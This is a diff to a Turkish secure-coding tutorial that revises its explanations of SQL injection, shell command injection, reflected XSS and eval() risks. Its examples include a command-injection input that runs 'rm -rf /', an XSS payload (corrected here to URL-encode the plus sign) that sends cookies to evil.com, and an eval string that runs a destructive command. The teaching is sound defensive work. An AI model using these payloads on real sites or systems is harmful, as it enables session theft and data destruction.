@@ -68,7 +68,7 @@ def get_user(email):
     return cursor.fetchone()
 ```
 
-Parameterized query'de veritabanı motoru SQL metnini önce derler, sonra parametreleri yerleştirir. Parametre asla SQL kodu olarak yorumlanmaz. `email` değişkeni ne içerirse içersin, sadece bir veri olarak kabul edilir.
+Parameterized query'de SQL metni ile veri birbirinden ayrı tutulur. SQLite gibi motorlar SQL'i önce derler, değeri sonra bağlar. psycopg2 gibi bazı sürücüler ise değeri güvenli biçimde tırnaklayıp sorguya kendisi yerleştirir. Sonuç aynıdır: parametre asla SQL kodu olarak yorumlanmaz. `email` değişkeni ne içerirse içersin, sadece bir veri olarak kabul edilir.
 
 {{< alert level="critical" >}}
 Python'da string formatlama (f-string, .format(), %) SQL sorgularında ASLA kullanılmamalıdır. Hepsi injection açığı oluşturur. String birleştirme (+) de aynı şekilde yasaktır. Veritabanı sürücüsünün parameterized query API'sini (Uygulama Programlama Arayüzü, İng. Application Programming Interface) kullan.
@@ -122,7 +122,7 @@ google.com; rm -rf /
 ping -c 1 google.com; rm -rf /
 ```
 
-`;` işletim sisteminde "yeni komut başla" demektir. İkinci komut (`rm -rf /`) tüm dosyaları siler.
+`;` kabukta (shell) "yeni komut başla" demektir. İkinci komut (`rm -rf /`) bütün dosyaları silmeye çalışır. Bazı sistemler komutu tam bu haliyle reddeder, ama saldırganın elinde sayısız başka komut vardır: gizli anahtarlarını okur, arka kapı bırakır, sıradaki sunucuya geçer.
 
 ### Doğru Kod (Güvenli)
 
@@ -198,10 +198,10 @@ def search():
 Saldırgan URL'ye şunu yazar:
 
 ```
-/search?q=<script>document.location='https://evil.com/steal?c='+document.cookie</script>
+/search?q=<script>document.location='https://evil.com/steal?c='%2Bdocument.cookie</script>
 ```
 
-Kullanıcının cookie'si saldırganın sitesine gönderilir.
+`%2B`, artı işaretinin URL'deki yazılışıdır; düz `+` yazılsa sunucu onu boşluk sayar. Cookie'de `HttpOnly` bayrağı yoksa kullanıcının cookie'si saldırganın sitesine gönderilir.
 
 ### Doğru Kod (Güvenli)
 
@@ -418,7 +418,7 @@ Hangi encode'un kullanılacağı, verinin nereye gideceğine bağlıdır. HTML s
 {{< /alert >}}
 
 {{< accordion question="eval() ve exec() neden tehlikeli?" id="eval-danger" >}}
-Python'da `eval()` ve `exec()` fonksiyonları string'i Python kodu olarak çalıştırır. Eğer bu string'in içinde kullanıcıdan gelen veri varsa, saldırgan Python kodu enjekte eder. `eval("__import__('os').system('rm -rf /')")` tek satırda sisteminizi siler. Altın kural: kullanıcı verisini ASLA eval() veya exec() fonksiyonuna verme. Hiçbir input validation bunu güvenli hale getiremez.
+Python'da `eval()` ve `exec()` fonksiyonları string'i Python kodu olarak çalıştırır. Eğer bu string'in içinde kullanıcıdan gelen veri varsa, saldırgan Python kodu enjekte eder. `eval("__import__('os').system('rm -rf /')")` tek satırda sisteminde komut çalıştırır. Altın kural: kullanıcı verisini ASLA eval() veya exec() fonksiyonuna verme. Hiçbir input validation bunu güvenli hale getiremez.
 {{< /accordion >}}
 
 {{< accordion question="ORM kullanırsam SQL injection biter mi?" id="orm-again" >}}
